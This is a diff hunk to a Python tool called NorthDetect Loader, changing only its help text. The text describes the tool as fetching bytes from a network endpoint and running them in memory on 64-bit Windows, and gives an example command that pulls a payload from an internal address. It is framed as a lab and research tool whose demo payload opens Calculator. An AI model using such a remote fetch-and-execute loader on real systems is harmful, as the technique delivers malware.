@@ -39,9 +39,8 @@ ABOUT = ("NorthDetect Loader is a loader for education, security research and la
          "given, and runs the bytes in its own memory on 64-bit Windows. The demo payload opens "
          "Calculator and nothing else.")
 EXAMPLES = ("examples:\n"
-            "  python loader.py                                   # the built-in endpoint, else endpoint.txt "
-            "next to the program\n"
-            "  python loader.py http://10.0.0.5:8000/payload      # any endpoint that answers with JSON")
+            "  python loader.py  # the endpoint inside the program, else endpoint.txt\n"
+            "  python loader.py http://10.0.0.5:8000/payload  # any endpoint with JSON")
 TIMEOUT = (5, 10)  # sekunder: anslutningen, sedan svaret
 
 # Den inbyggda endpointen: loadern serverar lasten på den här adressen och
